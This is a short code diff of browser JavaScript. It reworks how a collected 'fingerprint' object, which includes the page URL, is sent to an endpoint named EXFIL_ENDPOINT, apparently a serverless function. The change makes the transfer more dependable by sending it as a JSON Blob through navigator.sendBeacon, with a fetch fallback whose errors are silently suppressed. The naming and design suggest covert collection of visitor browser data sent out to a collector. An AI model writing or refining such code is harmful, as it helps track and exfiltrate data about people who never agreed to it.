@@ -103,15 +103,20 @@
           url: window.location.href
         };
 
+        const jsonData = JSON.stringify(fingerprint);
+
         // Send to your Vercel Function
+        // Use sendBeacon with a Blob to ensure it's treated as JSON
         if (navigator.sendBeacon) {
-          navigator.sendBeacon(EXFIL_ENDPOINT, JSON.stringify(fingerprint));
+          const blob = new Blob([jsonData], { type: 'application/json' });
+          navigator.sendBeacon(EXFIL_ENDPOINT, blob);
         } else {
+          // Fallback for older browsers
           fetch(EXFIL_ENDPOINT, {
             method: 'POST',
             mode: 'same-origin',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(fingerprint)
+            body: jsonData
           }).catch(() => {});
         }
       }
